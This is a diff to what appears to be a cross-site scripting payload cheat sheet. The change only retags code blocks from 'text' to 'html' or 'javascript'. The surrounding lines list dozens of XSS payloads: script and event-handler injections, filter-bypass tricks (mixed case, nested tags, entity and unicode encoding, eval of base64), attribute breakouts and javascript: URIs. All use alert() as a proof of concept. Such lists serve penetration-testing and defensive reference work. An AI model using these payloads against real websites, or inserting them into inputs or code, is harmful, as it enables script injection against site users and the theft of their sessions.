@@ -41,43 +41,43 @@ Cross-Site Scripting (XSS) allows injected HTML or JavaScript to execute in a vi
 <summary>Basic Payloads</summary>
 
 {% code title="Classic script injection" overflow="wrap" %}
-```text
+```html
 <script>alert(1)</script>
 ```
 {% endcode %}
 
 {% code title="Show current domain" overflow="wrap" %}
-```text
+```html
 <script>alert(document.domain)</script>
 ```
 {% endcode %}
 
 {% code title="Exfiltrate cookies" overflow="wrap" %}
-```text
+```html
 <script>alert(document.cookie)</script>
 ```
 {% endcode %}
 
 {% code title="Image error handler" overflow="wrap" %}
-```text
+```html
 <img src=x onerror=alert(1)>
 ```
 {% endcode %}
 
 {% code title="SVG load event" overflow="wrap" %}
-```text
+```html
 <svg onload=alert(1)>
 ```
 {% endcode %}
 
 {% code title="Body load event" overflow="wrap" %}
-```text
+```html
 <body onload=alert(1)>
 ```
 {% endcode %}
 
 {% code title="Autofocus input" overflow="wrap" %}
-```text
+```html
 <input onfocus=alert(1) autofocus>
 ```
 {% endcode %}
@@ -89,13 +89,13 @@ Cross-Site Scripting (XSS) allows injected HTML or JavaScript to execute in a vi
 {% endcode %}
 
 {% code title="Details toggle event" overflow="wrap" %}
-```text
+```html
 <details open ontoggle=alert(1)>
 ```
 {% endcode %}
 
 {% code title="Video error handler" overflow="wrap" %}
-```text
+```html
 <video src=x onerror=alert(1)>
 ```
 {% endcode %}
@@ -107,25 +107,25 @@ Cross-Site Scripting (XSS) allows injected HTML or JavaScript to execute in a vi
 <summary>Event Handlers</summary>
 
 {% code title="Mouse over event" overflow="wrap" %}
-```text
+```html
 <div onmouseover="alert(1)">hover me</div>
 ```
 {% endcode %}
 
 {% code title="Mouse enter event" overflow="wrap" %}
-```text
+```html
 <div onmouseenter="alert(1)">hover me</div>
 ```
 {% endcode %}
 
 {% code title="Click handler" overflow="wrap" %}
-```text
+```html
 <a href="#" onclick="alert(1)">click</a>
 ```
 {% endcode %}
 
 {% code title="Blur with autofocus trick" overflow="wrap" %}
-```text
+```html
 <input onblur=alert(1) autofocus><input autofocus>
 ```
 {% endcode %}
@@ -149,19 +149,19 @@ Cross-Site Scripting (XSS) allows injected HTML or JavaScript to execute in a vi
 {% endcode %}
 
 {% code title="Audio loadstart event" overflow="wrap" %}
-```text
+```html
 <audio src onloadstart=alert(1)>
 ```
 {% endcode %}
 
 {% code title="Form submit handler" overflow="wrap" %}
-```text
+```html
 <form onsubmit=alert(1)><input type=submit>
 ```
 {% endcode %}
 
 {% code title="Object with javascript URI" overflow="wrap" %}
-```text
+```html
 <object data="javascript:alert(1)">
 ```
 {% endcode %}
@@ -173,55 +173,55 @@ Cross-Site Scripting (XSS) allows injected HTML or JavaScript to execute in a vi
 <summary>Filter Bypass</summary>
 
 {% code title="Mixed case bypass" overflow="wrap" %}
-```text
+```html
 <ScRiPt>alert(1)</ScRiPt>
 ```
 {% endcode %}
 
 {% code title="Nested tag bypass" overflow="wrap" %}
-```text
+```html
 <scr<script>ipt>alert(1)</scr</script>ipt>
 ```
 {% endcode %}
 
 {% code title="Template literal instead of parentheses" overflow="wrap" %}
-```text
+```html
 <script>alert`1`</script>
 ```
 {% endcode %}
 
 {% code title="HTML entity encoding" overflow="wrap" %}
-```text
+```html
 <img src=x onerror="&#97;&#108;&#101;&#114;&#116;(1)">
 ```
 {% endcode %}
 
 {% code title="Unicode escape in JS" overflow="wrap" %}
-```text
+```html
 <img src=x onerror=\u0061lert(1)>
 ```
 {% endcode %}
 
 {% code title="Slash instead of space" overflow="wrap" %}
-```text
+```html
 <img/src=x onerror=alert(1)>
 ```
 {% endcode %}
 
 {% code title="Comment to close tag" overflow="wrap" %}
-```text
+```html
 <img src=x onerror=alert(1)//>
 ```
 {% endcode %}
 
 {% code title="SVG no-space tag" overflow="wrap" %}
-```text
+```html
 <svg/onload=alert(1)>
 ```
 {% endcode %}
 
 {% code title="Break out of attribute" overflow="wrap" %}
-```text
+```html
 "><img src=x onerror=alert(1)>
 ```
 {% endcode %}
@@ -233,13 +233,13 @@ Cross-Site Scripting (XSS) allows injected HTML or JavaScript to execute in a vi
 {% endcode %}
 
 {% code title="Close and reopen script" overflow="wrap" %}
-```text
+```html
 </script><script>alert(1)</script>
 ```
 {% endcode %}
 
 {% code title="Void href with event" overflow="wrap" %}
-```text
+```html
 <a href="javascript:void(0)" onmouseover=alert(1)>x</a>
 ```
 {% endcode %}
@@ -263,7 +263,7 @@ jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */oNcliCk=alert() )//%0D%0A%0d%0a//</stYle/</
 {% endcode %}
 
 {% code title="Short attribute escape polyglot" overflow="wrap" %}
-```text
+```html
 "><svg/onload=alert(1)>//
 ```
 {% endcode %}
@@ -305,13 +305,13 @@ data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==
 {% endcode %}
 
 {% code title="window.name injection" overflow="wrap" %}
-```text
+```javascript
 window.name='<script>alert(1)</script>'
 ```
 {% endcode %}
 
 {% code title="Location assignment" overflow="wrap" %}
-```text
+```javascript
 document.location="javascript:alert(1)"
 ```
 {% endcode %}
@@ -359,13 +359,13 @@ document.location="javascript:alert(1)"
 {% endcode %}
 
 {% code title="Base64 eval" overflow="wrap" %}
-```text
+```html
 <script>eval(atob("YWxlcnQoMSk="))</script>
 ```
 {% endcode %}
 
 {% code title="fromCharCode eval" overflow="wrap" %}
-```text
+```html
 <script>eval(String.fromCharCode(97,108,101,114,116,40,49,41))</script>
 ```
 {% endcode %}
